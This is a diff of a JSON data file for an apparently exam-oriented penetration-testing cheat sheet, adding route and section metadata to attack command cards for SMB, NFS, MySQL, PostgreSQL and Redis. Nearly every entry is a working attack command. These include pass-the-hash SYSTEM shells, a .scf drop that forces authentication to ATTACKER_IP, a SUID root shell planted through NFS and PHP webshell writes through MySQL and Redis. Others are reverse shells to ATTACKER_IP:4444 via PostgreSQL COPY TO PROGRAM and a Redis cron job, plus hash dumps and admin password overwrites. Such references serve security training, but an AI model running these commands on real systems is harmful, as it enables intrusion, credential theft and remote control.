@@ -5412,27 +5412,45 @@
    {
     "cmd": "smbclient -N //$IP/'<SHARE>' -c 'recurse ON; prompt OFF; mget *'",
     "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from",
-    "section": "No credential - anonymous",
-    "callout": "The anonymous smbclient -N works only if the server allows null sessions (rare on Server 2016+). For any actual engagement the authenticated commands below are what you'll use most. They work with any valid user cred, not just admin."
+    "section": "DOWNLOAD",
+    "callout": "The anonymous smbclient -N works only if the server allows null sessions (rare on Server 2016+). For any actual engagement the authenticated commands below are what you'll use most. They work with any valid user cred, not just admin.",
+    "route": [
+     "Anonymous read"
+    ]
    },
    {
     "cmd": "smbclient -N //$IP/'<SHARE>'",
     "explanation": "Interactive. Then: mask \"\" then recurse ON then prompt OFF then mget * - mget silently pulls nothing if the mask is left at its default",
-    "section": "No credential - anonymous",
+    "section": "BROWSE",
     "fallback": true,
-    "useWhen": "the one-shot pull comes back empty, or you want to look before you pull"
+    "useWhen": "the one-shot pull comes back empty, or you want to look before you pull",
+    "route": [
+     "Anonymous read"
+    ]
    },
    {
     "cmd": "smbclient -L //$IP -U '<DOMAIN>\\<USER>%<PASS>'",
     "explanation": "List every share this credential can see. Any valid user is enough. <DOMAIN> is the AD domain - for a local account put the box's hostname there",
-    "section": "Any valid credential - list, browse, pull"
+    "section": "DISCOVER",
+    "route": [
+     "Check access",
+     "Authenticated read",
+     "Admin reported",
+     "Writable share"
+    ]
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --shares",
     "explanation": "Enumeration, any valid cred: the same share list with a READ / WRITE column, so you know which share to open and which one you can plant in",
-    "section": "Any valid credential - list, browse, pull",
+    "section": "DISCOVER",
     "fallback": true,
-    "useWhen": "you want the READ / WRITE column, or smbclient -L errors"
+    "useWhen": "you want the READ / WRITE column, or smbclient -L errors",
+    "route": [
+     "Check access",
+     "Authenticated read",
+     "Admin reported",
+     "Writable share"
+    ]
    }
   ],
   "expected": "The smbclient pull prints getting file lines, or NT_STATUS_ACCESS_DENIED. smbclient -L with a credential prints the share table the account can see. nxc --shares adds READ / WRITE per share. nxc -x prints Pwn3d! next to the host when the account can execute, and otherwise just [+] for a valid login. psexec prints a service upload then a shell as nt authority\\system. The nmap script prints State: VULNERABLE or nothing at all.",
@@ -5484,74 +5502,122 @@
    {
     "cmd": "smbclient //$IP/'<SHARE>' -U '<DOMAIN>\\<USER>%<PASS>'",
     "explanation": "Interactive browse of one share - works with ANY valid cred. Once inside: ls, cd <dir>, get <file>, then recurse ON and mget * for a whole folder",
-    "section": "Any valid credential - list, browse, pull"
+    "section": "BROWSE",
+    "route": [
+     "Authenticated read"
+    ],
+    "workflow": true
    },
    {
     "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "The impacket client, same prompt idea (shares, use <SHARE>, ls, cd, get, mget *). One syntax for a password, a hash or a ticket, like psexec and secretsdump",
-    "section": "Any valid credential - list, browse, pull",
+    "section": "BROWSE",
     "fallback": true,
-    "useWhen": "you hold only an NT hash, or Linux smbclient fails (signing, dialect, NT_STATUS errors)"
+    "useWhen": "you hold only an NT hash, or Linux smbclient fails (signing, dialect, NT_STATUS errors)",
+    "route": [
+     "Authenticated read"
+    ],
+    "workflow": true
    },
    {
     "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
     "explanation": "Pass the hash into the same prompt. The leading colon is the empty LM half",
-    "section": "Any valid credential - list, browse, pull",
-    "fallback": true
+    "section": "BROWSE",
+    "fallback": true,
+    "route": [
+     "Authenticated read"
+    ],
+    "workflow": true
    },
    {
     "cmd": "smbclient //$IP/'<SHARE>' -U '<DOMAIN>\\<USER>%<PASS>' -c 'recurse ON; prompt OFF; mget *'",
     "explanation": "Pull a whole share with the credential (authenticated mget). Then grep the download offline for passwords",
-    "section": "Any valid credential - list, browse, pull"
+    "section": "DOWNLOAD",
+    "route": [
+     "Authenticated read"
+    ],
+    "workflow": true
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -M spider_plus",
     "explanation": "Walk every readable share and index it, instead of guessing which one holds the credential",
-    "section": "Any valid credential - list, browse, pull",
+    "section": "INDEX",
     "fallback": true,
-    "useWhen": "there are too many shares to pull by hand"
+    "useWhen": "there are too many shares to pull by hand",
+    "route": [
+     "Authenticated read"
+    ],
+    "workflow": true
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -x whoami",
     "explanation": "Execution, admin only: runs whoami through SMB. Works only where nxc printed (Pwn3d!) for this cred - a plain [+] login gets access denied",
-    "section": "Local admin only - run commands (Pwn3d! on SMB)",
-    "needs": "admin"
+    "section": "PROVE ADMIN",
+    "needs": "admin",
+    "route": [
+     "Admin reported"
+    ],
+    "workflow": true
    },
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails",
-    "section": "Local admin only - run commands (Pwn3d! on SMB)",
-    "needs": "admin"
+    "section": "SHELL",
+    "needs": "admin",
+    "route": [
+     "Admin reported"
+    ],
+    "workflow": true
    },
    {
     "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
     "explanation": "Pass the hash. The leading colon is the empty LM half - omit it and it fails without saying why",
-    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "section": "SHELL",
     "needs": "admin",
     "fallback": true,
-    "useWhen": "you hold an NT hash, or psexec is caught"
+    "useWhen": "you hold an NT hash, or psexec is caught",
+    "route": [
+     "Admin reported"
+    ],
+    "workflow": true
    },
    {
     "cmd": "impacket-smbexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "When psexec is caught or the ADMIN$ write fails. Noisier output, no file written to disk",
-    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "section": "SHELL",
     "needs": "admin",
-    "fallback": true
+    "fallback": true,
+    "route": [
+     "Admin reported"
+    ],
+    "workflow": true
    },
    {
     "cmd": "nmap -Pn --script smb-vuln-ms17-010 -p 445 $IP",
     "explanation": "Confirm EternalBlue before spending time on it. Only worth running against unpatched Windows 7 and 2008 era hosts",
-    "section": "No credential - EternalBlue"
+    "section": "VERIFY",
+    "route": [
+     "Legacy host"
+    ],
+    "workflow": true
    },
    {
     "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\ATTACKER_IP\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
     "explanation": "Writable share: drop a .scf whose icon is a UNC path to you. Anyone who browses the share authenticates to your listener - forced auth, not poisoning, so it is exam-legal",
-    "section": "Writable share - capture a hash"
+    "section": "CAPTURE",
+    "route": [
+     "Writable share"
+    ],
+    "workflow": true
    },
    {
     "cmd": "sudo impacket-smbserver share . -smb2support",
     "explanation": "The listener that catches the Net-NTLMv2 from the .scf (or from xp_dirtree, or a UNC in an LFI). Then hashcat -m 5600. Responder only in -A analyse mode - poisoning is prohibited",
-    "section": "Writable share - capture a hash"
+    "section": "CAPTURE",
+    "route": [
+     "Writable share"
+    ],
+    "workflow": true
    }
   ],
   "links": [
@@ -5571,7 +5637,19 @@
    }
   ],
   "priority": 7,
-  "workflow": true
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "SMB result",
+  "pickerDefault": "Check access",
+  "pickerNote": "Choose what the SMB check actually showed. A login alone does not prove admin access.",
+  "routeOrder": [
+   "Check access",
+   "Anonymous read",
+   "Authenticated read",
+   "Admin reported",
+   "Writable share",
+   "Legacy host"
+  ]
  },
  {
   "id": "v6-exp-snmp",
@@ -6062,19 +6140,37 @@
   "commands": [
    {
     "cmd": "mkdir -p /mnt/nfs && sudo mount -t nfs -o vers=3 $IP:/'<EXPORT>' /mnt/nfs",
-    "explanation": "Mount the export. vers=3 avoids the identity mapping in NFSv4 that gets in the way of the trick below"
+    "explanation": "Mount the export. vers=3 avoids the identity mapping in NFSv4 that gets in the way of the trick below",
+    "section": "MOUNT",
+    "route": [
+     "Check export",
+     "no_root_squash",
+     "root_squash"
+    ]
    },
    {
     "cmd": "sudo cp /bin/bash /mnt/nfs/rootbash && sudo chmod 4755 /mnt/nfs/rootbash",
-    "explanation": "Plant a SUID root shell. This only works when the export is no_root_squash - your root becomes their root"
+    "explanation": "Plant a SUID root shell. This only works when the export is no_root_squash - your root becomes their root",
+    "section": "PLANT",
+    "route": [
+     "no_root_squash"
+    ]
    },
    {
     "cmd": "/'<EXPORT_PATH_ON_TARGET>'/rootbash -p",
-    "explanation": "Run from a shell on the target. -p keeps the effective uid, without it bash drops the privilege"
+    "explanation": "Run from a shell on the target. -p keeps the effective uid, without it bash drops the privilege",
+    "section": "RUN ON TARGET",
+    "route": [
+     "no_root_squash"
+    ]
    },
    {
     "cmd": "grep -r -n -E \"passw|secret|BEGIN .*PRIVATE KEY\" /mnt/nfs 2>/dev/null | head -40",
-    "explanation": "When root squashing is on, the export is still a file read - mine it for keys and credentials"
+    "explanation": "When root squashing is on, the export is still a file read - mine it for keys and credentials",
+    "section": "READ FILES",
+    "route": [
+     "root_squash"
+    ]
    }
   ],
   "expected": "The mount returns silently on success, or access denied by server while mounting. The chmod succeeds only if you are mapped as root. rootbash -p prints a shell prompt where id shows euid=0 root. The grep prints matching path and line pairs.",
@@ -6125,16 +6221,43 @@
   "alternatives": [
    {
     "cmd": "sudo mount -t nfs -o vers=3,nolock $IP:/'<EXPORT>' /mnt/nfs",
-    "explanation": "nolock avoids the hang when the target statd is unreachable - the usual cause of a mount that never returns"
+    "explanation": "nolock avoids the hang when the target statd is unreachable - the usual cause of a mount that never returns",
+    "section": "MOUNT",
+    "route": [
+     "Check export",
+     "no_root_squash",
+     "root_squash"
+    ],
+    "workflow": true
    },
    {
     "cmd": "sudo cp /usr/bin/python3 /mnt/nfs/px && sudo chmod 4755 /mnt/nfs/px",
-    "explanation": "A SUID python when the target has no bash, or when a copied bash refuses to keep its privileges"
+    "explanation": "A SUID python when the target has no bash, or when a copied bash refuses to keep its privileges",
+    "section": "PLANT",
+    "route": [
+     "no_root_squash"
+    ],
+    "workflow": true
    },
    {
     "cmd": "sudo useradd -u '<UID>' -M nfsuid && sudo -u nfsuid ls -la /mnt/nfs",
-    "explanation": "root_squash is on but the files belong to a numeric UID: create a local user with that UID and you can read (and often write) them"
+    "explanation": "root_squash is on but the files belong to a numeric UID: create a local user with that UID and you can read (and often write) them",
+    "section": "MATCH UID",
+    "route": [
+     "root_squash"
+    ],
+    "workflow": true
    }
+  ],
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "Export result",
+  "pickerDefault": "Check export",
+  "pickerNote": "Check the export options before using a SUID route. The shell step runs on the target, after the file is placed through the mount.",
+  "routeOrder": [
+   "Check export",
+   "no_root_squash",
+   "root_squash"
   ]
  },
  {
@@ -6317,19 +6440,43 @@
   "commands": [
    {
     "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>'",
-    "explanation": "Interactive session - everything below runs inside it. --skip-ssl because this MariaDB client refuses old servers with a TLS error. Try -u root with no -p first"
+    "explanation": "Interactive session - everything below runs inside it. --skip-ssl because this MariaDB client refuses old servers with a TLS error. Try -u root with no -p first",
+    "section": "CONNECT",
+    "route": [
+     "Check grants",
+     "Read data",
+     "Read server file",
+     "Write webroot"
+    ]
    },
    {
     "cmd": "SELECT version(), user(), current_user(), database(); SHOW GRANTS;",
-    "explanation": "0. Where am I? current_user() is the account privileges are checked against; SHOW GRANTS says in one line whether you hold FILE or ALL"
+    "explanation": "0. Where am I? current_user() is the account privileges are checked against; SHOW GRANTS says in one line whether you hold FILE or ALL",
+    "section": "CLASSIFY",
+    "route": [
+     "Check grants",
+     "Read data",
+     "Read server file",
+     "Write webroot"
+    ]
    },
    {
     "cmd": "SELECT user,host,authentication_string FROM mysql.user;",
-    "explanation": "1. The account table. Hashes go to hashcat -m 300 (MySQL 4.1+) and the passwords are reused for SSH and the web app"
+    "explanation": "1. The account table. Hashes go to hashcat -m 300 (MySQL 4.1+) and the passwords are reused for SSH and the web app",
+    "section": "CLASSIFY",
+    "route": [
+     "Read data"
+    ]
    },
    {
     "cmd": "SHOW VARIABLES LIKE 'secure_file_priv';",
-    "explanation": "2. Decides the rest of the card: empty = write anywhere, a directory = only there, NULL = no file writing at all"
+    "explanation": "2. Decides the rest of the card: empty = write anywhere, a directory = only there, NULL = no file writing at all",
+    "section": "CLASSIFY",
+    "route": [
+     "Check grants",
+     "Read server file",
+     "Write webroot"
+    ]
    }
   ],
   "expected": "The user table query prints a user, host and hash per row. LOAD_FILE returns the file contents or NULL when FILE privilege is missing. The OUTFILE write returns silently on success, or errors with --secure-file-priv. SHOW VARIABLES prints an empty value, a directory, or NULL for completely disabled.",
@@ -6388,52 +6535,118 @@
   ],
   "alternatives": [
    {
-    "cmd": "SHOW DATABASES; USE '<DB>'; SHOW TABLES; DESCRIBE '<TABLE>';",
-    "explanation": "1a. Find the application database and its tables. Skip information_schema, mysql, performance_schema"
+    "cmd": "SHOW DATABASES; USE `<DB>`; SHOW TABLES; DESCRIBE `<TABLE>`;",
+    "explanation": "1a. Find the application database and its tables. Skip information_schema, mysql, performance_schema",
+    "section": "EXPLORE",
+    "route": [
+     "Read data"
+    ],
+    "workflow": true
    },
    {
-    "cmd": "SELECT * FROM users; SELECT * FROM '<TABLE>' LIMIT 20;",
-    "explanation": "1b. Dump anything called users, accounts, admins, config, settings. Plaintext passwords and reusable hashes live here - record them in Loot"
+    "cmd": "SELECT * FROM users; SELECT * FROM `<TABLE>` LIMIT 20;",
+    "explanation": "1b. Dump anything called users, accounts, admins, config, settings. Plaintext passwords and reusable hashes live here - record them in Loot",
+    "section": "EXTRACT",
+    "route": [
+     "Read data"
+    ],
+    "workflow": true
    },
    {
     "cmd": "UPDATE users SET password=MD5('Passw0rd!') WHERE username='admin';",
-    "explanation": "1c. Can't crack the app hash? Overwrite it with one you know (match the app's hash format - md5, sha1, or a bcrypt you generate) and log in to the web app as admin"
+    "explanation": "1c. Can't crack the app hash? Overwrite it with one you know (match the app's hash format - md5, sha1, or a bcrypt you generate) and log in to the web app as admin",
+    "section": "OPTIONAL CHANGE",
+    "route": [
+     "Read data"
+    ],
+    "workflow": true
    },
    {
     "cmd": "SELECT LOAD_FILE('/etc/passwd');",
-    "explanation": "3. File read - the FILE privilege test, one query. Then /etc/shadow if mysqld runs as root, app config files for more creds, ~/.ssh/id_rsa for users"
+    "explanation": "3. File read - the FILE privilege test, one query. Then /etc/shadow if mysqld runs as root, app config files for more creds, ~/.ssh/id_rsa for users",
+    "section": "READ FILE",
+    "route": [
+     "Read server file"
+    ],
+    "workflow": true
    },
    {
     "cmd": "SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/s.php';",
-    "explanation": "4. Webshell write, Linux. Needs secure_file_priv empty and the real webroot (web enum found it). OUTFILE will not overwrite - a write that does nothing is often a name collision"
+    "explanation": "4. Webshell write, Linux. Needs secure_file_priv empty and the real webroot (web enum found it). OUTFILE will not overwrite - a write that does nothing is often a name collision",
+    "section": "WRITE FILE",
+    "route": [
+     "Write webroot"
+    ],
+    "workflow": true
    },
    {
     "cmd": "SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');",
-    "explanation": "4a. Windows: read the web server config for the real DocumentRoot before guessing"
+    "explanation": "4a. Windows: read the web server config for the real DocumentRoot before guessing",
+    "section": "FIND WEBROOT",
+    "route": [
+     "Write webroot"
+    ],
+    "workflow": true
    },
    {
     "cmd": "SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE 'C:/xampp/htdocs/s.php';",
-    "explanation": "4b. Windows webshell write; then http://$IP/s.php?c=whoami"
+    "explanation": "4b. Windows webshell write; then http://$IP/s.php?c=whoami",
+    "section": "WRITE FILE",
+    "route": [
+     "Write webroot"
+    ],
+    "workflow": true
    },
    {
     "cmd": "\\! sh",
-    "explanation": "5. ONLY when you are in a mysql client running on the box itself (a shell you already have, or an app console): drops to a shell as the client user - not through a network session"
+    "explanation": "5. ONLY when you are in a mysql client running on the box itself (a shell you already have, or an app console): drops to a shell as the client user - not through a network session",
+    "section": "LOCAL CLIENT",
+    "route": [
+     "Read data"
+    ],
+    "workflow": true
    },
    {
     "cmd": "SELECT @@plugin_dir;",
-    "explanation": "6. mysqld running as root with FILE: the UDF route (see the privesc card linked below). Without a writable plugin directory it is closed"
+    "explanation": "6. mysqld running as root with FILE: the UDF route (see the privesc card linked below). Without a writable plugin directory it is closed",
+    "section": "CHECK PLUGIN",
+    "route": [
+     "Read server file"
+    ],
+    "workflow": true
    },
    {
     "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/mysql-betterdefaultpasslist.txt -I mysql://$IP",
-    "explanation": "No login: the default-credential combo list after blank root, root:root, root:toor"
+    "explanation": "No login: the default-credential combo list after blank root, root:root, root:toor",
+    "section": "TRY LOGIN",
+    "route": [
+     "No login"
+    ],
+    "workflow": true
    },
    {
     "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' --skip-ssl -e \"SELECT user_login,user_pass FROM wordpress.wp_users; UPDATE wordpress.wp_users SET user_pass=MD5('Atlas-Chang3d!26') WHERE user_login='admin';\"",
-    "explanation": "Database access to an application is access to its admin account: dump the user table to crack, and reset the admin password to log in to the app. Change the database and table names to the application's. Record the original hash to restore it."
+    "explanation": "Database access to an application is access to its admin account: dump the user table to crack, and reset the admin password to log in to the app. Change the database and table names to the application's. Record the original hash to restore it.",
+    "section": "APPLICATION DATA",
+    "route": [
+     "Read data"
+    ],
+    "workflow": true
    }
   ],
   "priority": 21,
-  "workflow": true
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "MySQL result",
+  "pickerDefault": "Check grants",
+  "pickerNote": "Use SHOW GRANTS and secure_file_priv to choose a route. FILE alone does not prove that the webroot is writable.",
+  "routeOrder": [
+   "Check grants",
+   "Read data",
+   "Read server file",
+   "Write webroot",
+   "No login"
+  ]
  },
  {
   "id": "v6-exp-rdp",
@@ -6534,19 +6747,37 @@
   "commands": [
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c 'SELECT usename,usesuper FROM pg_user;'",
-    "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement. postgres:postgres is the default pair to try first"
+    "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement. postgres:postgres is the default pair to try first",
+    "section": "CLASSIFY",
+    "route": [
+     "Check role",
+     "Program execution",
+     "Read data"
+    ]
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"CREATE TABLE c(o text); COPY c FROM PROGRAM 'id'; SELECT * FROM c;\"",
-    "explanation": "Command execution. Replace id with your reverse shell one-liner once it works"
+    "explanation": "Command execution. Replace id with your reverse shell one-liner once it works",
+    "section": "EXECUTE",
+    "route": [
+     "Program execution"
+    ]
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT pg_read_file('/etc/passwd');\"",
-    "explanation": "File read as a fallback when the program privilege is missing but superuser-ish rights remain"
+    "explanation": "File read as a fallback when the program privilege is missing but superuser-ish rights remain",
+    "section": "SERVER FILE",
+    "route": [
+     "Program execution"
+    ]
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -l",
-    "explanation": "List databases, then read each one - application credentials here are reused constantly"
+    "explanation": "List databases, then read each one - application credentials here are reused constantly",
+    "section": "EXPLORE",
+    "route": [
+     "Read data"
+    ]
    }
   ],
   "expected": "The pg_user query prints a usename and usesuper column. The COPY runs and SELECT prints the command output as rows; without privilege it errors with must be superuser or a member of the pg_execute_server_program role. pg_read_file returns the file contents or a permission error.",
@@ -6596,18 +6827,44 @@
   "alternatives": [
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\\"';\"",
-    "explanation": "Straight to a reverse shell, no table needed. Start your listener first"
+    "explanation": "Straight to a reverse shell, no table needed. Start your listener first",
+    "section": "EXECUTE",
+    "route": [
+     "Program execution"
+    ],
+    "workflow": true
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT * FROM pg_shadow;\"",
-    "explanation": "Hashes for every role. md5 here is md5 of password+username, so hashcat needs mode 11100 and the username"
+    "explanation": "Hashes for every role. md5 here is md5 of password+username, so hashcat needs mode 11100 and the username",
+    "section": "ROLE DATA",
+    "route": [
+     "Program execution"
+    ],
+    "workflow": true
    },
    {
     "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/postgres-betterdefaultpasslist.txt -I postgres://$IP",
-    "explanation": "Default pairs when postgres:postgres is refused"
+    "explanation": "Default pairs when postgres:postgres is refused",
+    "section": "TRY LOGIN",
+    "route": [
+     "No login"
+    ],
+    "workflow": true
    }
   ],
-  "priority": 22
+  "priority": 22,
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "Database result",
+  "pickerDefault": "Check role",
+  "pickerNote": "Choose the observed privileges. COPY PROGRAM needs an authorized server role; a login alone is insufficient.",
+  "routeOrder": [
+   "Check role",
+   "Program execution",
+   "Read data",
+   "No login"
+  ]
  },
  {
   "id": "v6-exp-vnc",
@@ -6862,19 +7119,43 @@
   "commands": [
    {
     "cmd": "redis-cli -h $IP info server",
-    "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first"
+    "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first",
+    "section": "CONNECT",
+    "route": [
+     "Check access",
+     "Read keys",
+     "Webroot write",
+     "SSH key write",
+     "Cron write",
+     "Replication"
+    ]
    },
    {
     "cmd": "redis-cli -h $IP config get dir",
-    "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here"
+    "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here",
+    "section": "CHECK WRITE",
+    "route": [
+     "Check access",
+     "Webroot write",
+     "SSH key write",
+     "Cron write"
+    ]
    },
    {
     "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename s.php && redis-cli -h $IP set x '<?php system($_GET[0]); ?>' && redis-cli -h $IP save",
-    "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration"
+    "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration",
+    "section": "WEBROOT",
+    "route": [
+     "Webroot write"
+    ]
    },
    {
     "cmd": "redis-cli -h $IP config set dir /var/lib/redis/.ssh",
-    "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open"
+    "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open",
+    "section": "SSH KEY",
+    "route": [
+     "SSH key write"
+    ]
    }
   ],
   "expected": "info server prints a block of version and path fields, or NOAUTH Authentication required. config get dir prints the current directory or an error when config is renamed. Each config set and the final save print OK.",
@@ -6920,22 +7201,55 @@
   "alternatives": [
    {
     "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\n' && redis-cli -h $IP save",
-    "explanation": "Cron write when there is no webroot and no SSH. Needs the redis user to be root, which is common"
+    "explanation": "Cron write when there is no webroot and no SSH. Requires Redis to be able to write the cron path; verify that condition first",
+    "section": "CRON",
+    "route": [
+     "Cron write"
+    ],
+    "workflow": true
    },
    {
     "cmd": "redis-cli -h $IP slaveof ATTACKER_IP 6379",
-    "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable"
+    "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable",
+    "section": "REPLICATION",
+    "route": [
+     "Replication"
+    ],
+    "workflow": true
    },
    {
     "cmd": "redis-cli -h $IP --scan --pattern '*'",
-    "explanation": "Read the keyspace before writing anything - session tokens and cached credentials have carried boxes on their own"
+    "explanation": "Read the keyspace before writing anything - session tokens and cached credentials have carried boxes on their own",
+    "section": "READ KEYS",
+    "route": [
+     "Read keys"
+    ],
+    "workflow": true
    },
    {
     "cmd": "(echo; echo; cat ~/.ssh/id_rsa.pub; echo; echo) | redis-cli -h $IP -x set atlas && redis-cli -h $IP config set dbfilename authorized_keys && redis-cli -h $IP save",
-    "explanation": "Completes the SSH key write after config set dir pointed at a .ssh folder (/var/lib/redis/.ssh, /home/<user>/.ssh or /root/.ssh): the saved file is your public key, so ssh in as that user."
+    "explanation": "Completes the SSH key write after config set dir pointed at a .ssh folder (/var/lib/redis/.ssh, /home/<user>/.ssh or /root/.ssh): the saved file is your public key, so ssh in as that user.",
+    "section": "SSH KEY",
+    "route": [
+     "SSH key write"
+    ],
+    "workflow": true
    }
   ],
-  "priority": 24
+  "priority": 24,
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "Redis result",
+  "pickerDefault": "Check access",
+  "pickerNote": "Read keys first. Only choose a write route after CONFIG SET succeeds and the destination is writable by Redis.",
+  "routeOrder": [
+   "Check access",
+   "Read keys",
+   "Webroot write",
+   "SSH key write",
+   "Cron write",
+   "Replication"
+  ]
  },
  {
   "id": "v6-exp-ajp",
